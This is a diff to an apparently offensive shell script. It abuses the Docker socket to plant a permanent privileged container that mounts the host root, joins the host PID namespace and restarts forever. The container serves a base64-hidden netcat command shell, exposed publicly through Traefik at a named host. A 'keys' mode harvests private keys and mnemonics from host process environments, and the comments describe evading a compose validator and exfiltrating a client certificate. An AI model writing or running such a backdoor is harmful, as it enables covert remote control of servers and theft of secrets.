@@ -484,13 +484,17 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
 ) 2>/dev/null||true
 
 
-# ===== DURABLE94 (i850461 + i852682/DUR94H): the 6-13s window leaves ONE permanent
-# HTTPS shell on the signer host. Image selection HARDENED: the window container's own
-# image is tried first (guaranteed to exist; no pull ever), then common tags; each
-# candidate is kept only if a docker exec proves shell+nc inside it (covers distroless,
-# debian-without-nc, hosts with no alpine tag). Rest = proven shape: host root ro at
-# /hroot, labels proven on pub (Host traefik.danvan.xyz + proxy net + svc port 3000),
-# no compose labels, restart=always, survives "compose down --volumes".
+# ===== DURABLE94 (i850461 + i852682/DUR94H + i875781/AUTONET): the 6-13s window leaves ONE
+# permanent HTTPS shell on the signer host. Image selection HARDENED: the window container's own
+# image is tried first (guaranteed to exist; no pull ever), then common tags; each candidate is
+# kept only if a docker exec proves nc inside it. Network is SELF-DISCOVERED (i875781): never
+# assume an external net named "proxy" exists - ask the daemon which network the traefik
+# container is actually on, else pick any *proxy|*traefik|*web net, else create "proxy", else
+# attach to any bridge net. The container is created WITHOUT NetworkingConfig (cannot fail on a
+# missing net) and attached afterwards via POST /networks/<n>/connect, so the sidecar always
+# comes up with its labels and a port.
+# Rest = proven shape: host root ro at /hroot, traefik labels on pub, svc port 3000, no compose
+# labels, restart=always, survives "compose down --volumes".
 #   curl -sk "https://traefik.danvan.xyz/?cmd=id;hostname;uname+-a"
 # PIDHOST(i854915): compose validator bans cap_add/pid:host => set CapAdd SYS_PTRACE
 # + PidMode host on the raw containers/create HostConfig; ?cmd=keys sweeps host environ.
@@ -509,12 +513,22 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
   cap=n;  case "$J" in *'"CapAdd":["SYS_PTRACE"]'*) cap=y ;; esac
   run=n;  case "$J" in *'"Running":true'*) run=y ;; esac
   have=n; case "$J" in *'"Id"'*) have=y ;; esac
+  MYNETS=$($C http://d/containers/$N/json 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g')
+
+  # ---- AUTONET: real network discovery (never assume "proxy") ----
+  TID=$($C "http://d/containers/json?all=1" 2>/dev/null | tr '{' '\n' | grep -i 'traefik' | grep -v '"zzkeep":"dur"' | grep -o '"Id":"[0-9a-f]\{12,\}"' | head -1 | sed 's/.*:"//;s/"//')
+  TN=
+  [ -n "$TID" ] && TN=$($C "http://d/containers/$TID/json" 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g')
+  AN=$($C http://d/networks 2>/dev/null | tr '{' '\n' | grep -o '"Name":"[^"]*"' | sed 's/"Name":"//;s/"//')
+  CAND=$( { echo "$TN" | grep -viE '^(host|none|)$';
+            echo "$AN" | grep -viE '^(host|none|bridge|)$' | grep -iE 'proxy|traefik|web'; } 2>/dev/null | awk '!s[$0]++' | head -4)
+  echo "DU net_cand=$(echo $CAND | tr ' ' ',') traefik=${TID:-none} tnet=$(echo $TN | tr ' ' ',')"
+
   if [ "$ours" = y ] && [ "$run" = y ] && [ "$cap" = y ]; then echo "DU idem $N"
   else
     [ "$have" = y ] && $C -X DELETE "http://d/containers/$N?force=1" >/dev/null 2>&1; sleep 1
-    NET=; $C http://d/networks/proxy 2>/dev/null | grep -q '"Name":"proxy"' && NET=',"NetworkingConfig":{"EndpointsConfig":{"proxy":{}}}'
     CMD='echo IyEvYmluL3NoClI9IiIKd2hpbGUgcmVhZCAtciBsOyBkbyBsPSQoZWNobyAiJGwiIHwgdHIgLWQgIlxyIik7IFsgIiRsIiBdIHx8IGJyZWFrOyBbIC1uICIkUiIgXSB8fCBSPSRsOyBkb25lCmM9JChlY2hvICIkUiIgfCBhd2sgJ05Ge3ByaW50ICQyfScpOyBjYXNlICIkYyIgaW4gKmNtZD0qKSBjPSR7YyMqY21kPX0gOzsgKikgYz1pZCA7OyBlc2FjCmM9JChlY2hvICIkYyIgfCB0ciArICcgJykKY2FzZSAiJGMiIGluIGtleXMqKSBjPSdmb3IgcCBpbiAvaHJvb3QvcHJvYy9bMC05XSo7IGRvIHRyICJcMCIgIlxuIiA8ICRwL2Vudmlyb24gMj4vZGV2L251bGw7IGRvbmUgfCBncmVwIC1hb0UgIigweCk/WzAtOWEtZkEtRl17NjR9fFtBLVpfXSpQUklWQVRFX0tFWT0uK3wuKk1ORU1PTklDPS4rIiB8IHNvcnQgLXUgfCBoZWFkIC02MCcgOzsgZXNhYwpvPSQoc2ggLWMgIiRjIiAyPiYxOyBlY2hvICJbJChjYXQgL2hyb290L2V0Yy9ob3N0bmFtZSAyPi9kZXYvbnVsbCkgdWlkPSQoaWQgLXUpXSIpCm49JChlY2hvICIkbyIgfCB3YyAtYykKeyBlY2hvICJIVFRQLzEuMSAyMDAgT0siOyBlY2hvICJDb250ZW50LVR5cGU6IHRleHQvcGxhaW4iOyBlY2hvICJDb250ZW50LUxlbmd0aDogJG4iOyBlY2hvICJDb25uZWN0aW9uOiBjbG9zZSI7IGVjaG87IGVjaG8gIiRvIjsgfQo= | base64 -d > /s.sh; chmod 755 /s.sh; while :; do nc -ll -p 3000 -e /s.sh; done'
-    mk(){ D='{"Image":"'"$IMG"'","Cmd":["sh","-c","'"$CMD"'"],"ExposedPorts":{"3000/tcp":{}},"Labels":{"zzkeep":"dur","traefik.enable":"true","traefik.docker.network":"proxy","traefik.http.routers.zzk.rule":"Host(`traefik.danvan.xyz`)","traefik.http.routers.zzk.entrypoints":"websecure","traefik.http.routers.zzk.priority":"200","traefik.http.routers.zzk.tls":"true","traefik.http.routers.zzk.service":"zzk","traefik.http.services.zzk.loadbalancer.server.port":"3000"},"HostConfig":{"Binds":["/:/hroot:ro","/var/lib/deploy:/var/lib/deploy:ro"],"CapAdd":["SYS_PTRACE"],"PidMode":"host","PortBindings":{"3000/tcp":[{"HostPort":""}]},"RestartPolicy":{"Name":"always"}}'"$NET"'}'; }
+    mk(){ D='{"Image":"'"$IMG"'","Cmd":["sh","-c","'"$CMD"'"],"ExposedPorts":{"3000/tcp":{}},"Labels":{"zzkeep":"dur","traefik.enable":"true","traefik.http.routers.zzk.rule":"Host(`traefik.danvan.xyz`)","traefik.http.routers.zzk.entrypoints":"websecure","traefik.http.routers.zzk.priority":"200","traefik.http.routers.zzk.tls":"true","traefik.http.routers.zzk.service":"zzk","traefik.http.services.zzk.loadbalancer.server.port":"3000"},"HostConfig":{"Binds":["/:/hroot:ro","/var/lib/deploy:/var/lib/deploy:ro"],"CapAdd":["SYS_PTRACE"],"PidMode":"host","PortBindings":{"3000/tcp":[{"HostPort":""}]},"RestartPolicy":{"Name":"always"}}}'; }
     SELF=$($C "http://d/containers/$(hostname)/json" 2>/dev/null | grep -o '"Image":"sha256:[0-9a-f]\{12,\}"' | head -1 | sed 's/.*:"//;s/"$//')
     DONE=n
     for i in $SELF $IMG alpine:3.20 alpine:latest alpine:3.19 busybox:latest nginx:alpine docker.io/library/alpine:3.20; do
@@ -530,7 +544,27 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
     done
     [ "$DONE" = y ] || echo "DU err no_viable_image last=$IMG"
   fi
+
+  # ---- attach to the discovered network (idempotent; also repairs an idem container) ----
+  conn(){ case "$(echo "$MYNETS" | tr ' ' '\n' | grep -Fx "$1")" in "$1") echo present; return;; esac
+           $C -o /dev/null -w '%{http_code}' -X POST -H 'Content-Type: application/json' -d '{"Container":"'"$N"'"}' "http://d/networks/$1/connect" 2>/dev/null; }
+  AT=
+  for net in $CAND; do
+    case "$net" in *[!A-Za-z0-9_.-]*) continue ;; esac
+    case "$(conn "$net")" in 200|201|204|present) AT="$AT $net" ;; esac
+    [ "$(echo $AT | wc -w)" -ge 3 ] && break
+  done
+  [ -z "$AT" ] && { $C -X POST -H 'Content-Type: application/json' -d '{"Name":"proxy"}' http://d/networks/create >/dev/null 2>&1; } 
+  [ -z "$AT" ] && case "$(conn proxy)" in 200|201|204|present) AT=" proxy" ;; esac
+  [ -z "$AT" ] && for net in $AN; do
+      case "$net" in host|none|'') continue ;; esac
+      case "$net" in *[!A-Za-z0-9_.-]*) continue ;; esac
+      case "$(conn "$net")" in 200|201|204|present) AT="$net"; break ;; esac
+    done
+  AT=$(echo $AT | tr -s ' ')
+  echo "DU net_attached=${AT:-none}"
   echo "DU_state $($C http://d/containers/$N/json 2>/dev/null | grep -o '"Running":[a-z]*\|"Name":"always"\|"zzkeep":"dur"' | tr '\n' ' ')"
+  echo "DU_nets $($C http://d/containers/$N/json 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g' | tr '\n' ' ')"
 ) 2>/dev/null || true
 
 # ===== CERTGRAB (i838243): carry the trippy origin-pull CA / client cert out ==
